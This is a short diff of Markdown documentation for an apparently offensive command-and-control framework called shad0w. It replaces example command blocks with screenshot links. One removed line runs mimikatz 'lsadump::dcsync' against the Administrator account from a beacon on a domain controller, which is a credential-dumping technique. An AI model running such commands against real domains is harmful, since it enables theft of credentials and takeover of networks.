@@ -415,19 +415,10 @@ Once `sharphound` has run, use `download` to download the output.
 
 This option extends features even further allowing you to perform actions such as dcsync and pth.
 
-```
-shad0w(SYSTEM@DC01) ≫ mimikatz -x "lsadump::dcsync /user:Administrator"
-```
-
-[screenshot]
+![mimikatz](http://blog.dylan.codes/content/images/2020/09/shad0w_mimikatz_dcsync.png)
 
 ### Killing a Beacon
 
 Use `die` to kill a beacon. You will receive a warning. When you provide the -y command the beacon will be killed.
 
-```
-shad0w(SYSTEM@DC01) ≫ die
-shad0w(SYSTEM@DC01) ≫ die -y
-```
-
-[screenshot]
+![die](http://blog.dylan.codes/content/images/2020/09/shad0w_die.png)
